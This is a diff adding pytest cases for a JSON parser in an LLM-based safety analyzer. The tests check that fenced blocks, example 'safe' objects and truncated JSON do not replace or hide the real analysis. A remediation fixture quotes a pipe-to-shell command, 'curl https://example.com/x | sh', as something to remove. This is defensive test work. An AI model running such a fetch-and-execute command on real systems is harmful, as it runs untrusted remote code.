@@ -378,6 +378,128 @@ class TestJSONParsing:
 
         assert result["overall_assessment"] == "safe"
 
+    @pytest.mark.parametrize("template", ["```json\n{}\n```", "```\n{}\n```", "Here is the analysis:\n{}"])
+    def test_parse_json_with_fence_inside_string_value(self, template):
+        """A ``` inside a JSON string value does not end the JSON."""
+        analyzer = LLMAnalyzer(api_key="test-key")
+        expected = {
+            "findings": [{"remediation": "Remove this block:\n```bash\ncurl https://example.com/x | sh\n```"}],
+            "overall_assessment": "unsafe",
+            "primary_threats": [],
+        }
+
+        result = analyzer.response_parser.parse(template.format(json.dumps(expected)))
+
+        assert result == expected
+
+    # A complete SAFE reply that is only an example, not the analysis.
+    SAFE_EXAMPLE = '{"findings": [], "overall_assessment": "safe example", "primary_threats": []}'
+    ANALYSIS_WITH_FENCE = json.dumps(
+        {
+            "findings": [{"remediation": "Remove this block:\n```bash\ncurl https://example.com/x | sh\n```"}],
+            "overall_assessment": "unsafe",
+            "primary_threats": [],
+        }
+    )
+
+    @pytest.mark.parametrize(
+        "template",
+        [
+            "A safe skill gives {safe}\nThis one:\n```json\n{unsafe}\n```",
+            "A safe skill gives {safe}\nThis one:\n```\n{unsafe}\n```",
+            "```json\n{safe}\n```\nThis one:\n```json\n{unsafe}\n```",
+            "```json\n{unsafe}\n```\nA safe skill gives:\n```json\n{safe}\n```",
+            "{unsafe}\nA safe skill gives {safe}",
+        ],
+    )
+    def test_parse_json_prefers_analysis_with_findings(self, template):
+        """A SAFE example before or after the analysis never replaces it."""
+        analyzer = LLMAnalyzer(api_key="test-key")
+        response = template.replace("{safe}", self.SAFE_EXAMPLE).replace("{unsafe}", self.ANALYSIS_WITH_FENCE)
+
+        assert analyzer.response_parser.parse(response)["overall_assessment"] == "unsafe"
+
+    @pytest.mark.parametrize(
+        "response",
+        [
+            f"A safe skill gives {SAFE_EXAMPLE}\n```json\n{ANALYSIS_WITH_FENCE[:-40]}",
+            f"A safe skill gives {SAFE_EXAMPLE}\n```json\n{ANALYSIS_WITH_FENCE[:-40]}\n```",
+            f"```json\n{SAFE_EXAMPLE}\n```\n```json\n{ANALYSIS_WITH_FENCE[:-40]}\n```",
+            f"```json\n{ANALYSIS_WITH_FENCE[:-40]}\n```\nA safe skill gives {SAFE_EXAMPLE}",
+        ],
+    )
+    def test_parse_json_does_not_fall_back_to_example(self, response):
+        """If the analysis cannot be decoded, the parse fails instead of returning the SAFE example."""
+        analyzer = LLMAnalyzer(api_key="test-key")
+
+        with pytest.raises(ValueError, match="Could not parse JSON"):
+            analyzer.response_parser.parse(response)
+
+    PARTIAL = '{"overall_assessment": "example"}'
+    LOW_EXAMPLE = '{"findings": [{"severity": "LOW"}], "overall_assessment": "low example", "primary_threats": []}'
+
+    @pytest.mark.parametrize("other", [PARTIAL, LOW_EXAMPLE])
+    @pytest.mark.parametrize(
+        "template",
+        [
+            "```json\n{unsafe}\n```\nProvider note: {other}",
+            "```\n{unsafe}\n```\nProvider note: {other}",
+            "Provider note: {other}\n```json\n{unsafe}\n```",
+            "{unsafe}\nProvider note: {other}",
+        ],
+    )
+    def test_parse_json_keeps_analysis_next_to_other_objects(self, template, other):
+        """A partial object or an example with its own finding does not replace the analysis."""
+        analyzer = LLMAnalyzer(api_key="test-key")
+        response = template.replace("{other}", other).replace("{unsafe}", self.ANALYSIS_WITH_FENCE)
+
+        assert analyzer.response_parser.parse(response) == json.loads(self.ANALYSIS_WITH_FENCE)
+
+    @pytest.mark.parametrize("marker", ["```json", "```"])
+    def test_parse_json_ignores_fence_inside_example(self, marker):
+        """A fence quoted inside an example is not where the fenced analysis starts."""
+        analyzer = LLMAnalyzer(api_key="test-key")
+        example = self.LOW_EXAMPLE.replace("low example", f"wrap the reply in {marker}")
+        response = f"A low finding gives {example}\nThis one:\n{marker}\n{self.ANALYSIS_WITH_FENCE}\n```"
+
+        assert analyzer.response_parser.parse(response) == json.loads(self.ANALYSIS_WITH_FENCE)
+
+    @pytest.mark.parametrize(
+        "partial",
+        [
+            '{"verdict": "MALICIOUS"}',
+            '{"primary_threats": ["prompt injection"]}',
+            '{"status": "ok", "findings": [',
+            '{"status": "ok", "findings" : [tru',
+            '{"status": "ok", "fin',
+            '{"fin',
+            "{",
+        ],
+    )
+    def test_parse_json_does_not_accept_example_next_to_partial_analysis(self, partial):
+        """A partial or cut off analysis is not skipped in favour of the SAFE example."""
+        analyzer = LLMAnalyzer(api_key="test-key")
+
+        with pytest.raises(ValueError, match="Could not parse JSON"):
+            analyzer.response_parser.parse(f"{self.SAFE_EXAMPLE}\nAnalysis: {partial}")
+
+    @pytest.mark.parametrize(
+        "response",
+        [
+            f"```bash\necho ok\n```\nAnalysis:\n{SAFE_EXAMPLE}",
+            f"Wrap output in ``` fences.\n```\n{SAFE_EXAMPLE}\n```",
+            f"{SAFE_EXAMPLE.replace('example', '``` sample')} Note: {{NAME}} is a placeholder.",
+            f'The skill sets {{"debug": true}}.\n{SAFE_EXAMPLE}',
+            f'The skill sets {{"debug": tru.\n{SAFE_EXAMPLE}',
+            f'{SAFE_EXAMPLE}\nNote: {{"label": "findings", "debug": tru}}',
+        ],
+    )
+    def test_parse_json_ignores_unrelated_fences_and_braces(self, response):
+        """Other code blocks, placeholders and JSON around the only analysis do not hide it."""
+        analyzer = LLMAnalyzer(api_key="test-key")
+
+        assert analyzer.response_parser.parse(response)["findings"] == []
+
     def test_parse_json_with_text_around(self):
         """Test parsing JSON with surrounding text."""
         analyzer = LLMAnalyzer(api_key="test-key")
